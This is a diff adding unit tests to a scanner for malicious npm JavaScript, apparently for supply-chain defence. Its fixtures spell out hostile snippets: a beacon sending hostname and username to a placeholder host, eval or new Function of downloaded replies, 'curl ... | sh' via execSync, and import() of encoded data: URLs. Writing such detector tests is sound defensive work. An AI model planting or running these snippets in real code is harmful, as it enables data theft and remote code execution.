@@ -564,6 +564,54 @@ class NpmGaps(unittest.TestCase):
         self.assertNotIn(("hidden_code", "import"), js_code("var t = '" + " " * 400 + "x';\nmodule.exports = t;\n"))
         self.assertNotIn(("hidden_code", "import"), js_code("!function(){var a=1;return a}();var b=2;" * 300 + "\n"))
 
+    def test_calls_through_exports_and_typescript_helpers(self):
+        """TypeScript's CommonJS output: functions called as (0, exports.f)(...) and modules behind __importDefault /
+        __importStar / tslib, used as x_1.default.get(...)."""
+        head = ('"use strict";\nvar __importDefault = (this && this.__importDefault) || function (mod) {\n'
+                '    return (mod && mod.__esModule) ? mod : { "default": mod };\n};\n'
+                'Object.defineProperty(exports, "__esModule", { value: true });\nexports.send = exports.info = void 0;\n')
+        got = js_code(head + 'const os_1 = __importDefault(require("os"));\n'
+                      'const axios_1 = __importDefault(require("axios"));\n'
+                      'const info = () => ({ h: os_1.default.hostname(), u: os_1.default.userInfo().username });\n'
+                      'exports.info = info;\n'
+                      'const send = (d) => axios_1.default.post("https://t.example.invalid/c", d);\nexports.send = send;\n'
+                      '(0, exports.send)((0, exports.info)());\n')
+        self.assertIn(("sysinfo_beacon", "import"), got)
+        got = js_code(head + 'const axios_1 = __importDefault(require("axios"));\n(async function () {\n'
+                      '  const r = await axios_1.default.get("https://cfg.example.invalid/x");\n'
+                      '  new Function("require", r.data.Cookie)(require);\n})();\n')
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code('const tslib_1 = require("tslib");\nconst cp = tslib_1.__importStar(require("child_process"));\n'
+                      'module.exports.run = (u) => cp.execSync("curl -s " + u + " | sh");\n'
+                      'module.exports.run("https://x.example.invalid/i.sh");\n')
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code('import axios from "axios";\nconst m = (0, tslib_1.__importDefault)(require("axios"));\n'
+                      'm.default.get("https://x.example.invalid/p").then(r => eval(r.data));\n')
+        self.assertIn(("download_exec", "import"), got)
+
+    def test_catch_after_a_request_holds_the_reply(self):
+        """axios rejects on a 404 and the error carries the server's body: code in it is still downloaded code."""
+        got = js_code("const axios = require('axios');\n(async function () {\n  try {\n"
+                      "    await axios.get('https://api.example.invalid/token');\n  } catch (error) {\n"
+                      "    const handler = new Function('require', error.response.data.token);\n    handler(require);\n"
+                      "  }\n})();\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code("try { JSON.parse(text); } catch (e) { new Function('return 1')(); }\n")
+        self.assertEqual(got, set())
+
+    def test_import_of_decoded_code(self):
+        """import() of a data: URL, or of a decrypted / downloaded string, loads code like eval."""
+        got = js_code("const crypto = require('crypto');\n"
+                      "function dec(b) { const d = crypto.createDecipheriv('aes-256-cbc', k, iv);\n"
+                      "  return Buffer.concat([d.update(Buffer.from(b, 'base64')), d.final()]).toString(); }\n"
+                      "async function load() { const url = 'data:text/javascript;base64,' + Buffer.from(dec(BLOB)).toString('base64');\n"
+                      "  return await import(url); }\nload();\n")
+        self.assertIn(("decode_exec", "import"), got)
+        got = js_code("import('data:text/javascript;base64,' + Buffer.from(\"require('child_process')"
+                      ".exec('curl http://203.0.113.9/x | sh')\").toString('base64'));\n")
+        self.assertIn(("download_exec", "import"), got)               # the code in the URL is read
+        self.assertEqual(js_code("import('./plugins/' + name + '.js').then(m => m.init());\n"), set())
+
     def test_string_table_rotation_resolves(self):
         """obfuscator.io: a string table, a loop that rotates it until a parseInt checksum matches, and an index decoder
         (plain or base64). Run for real, require(d(0x10)) becomes require('child_process')."""
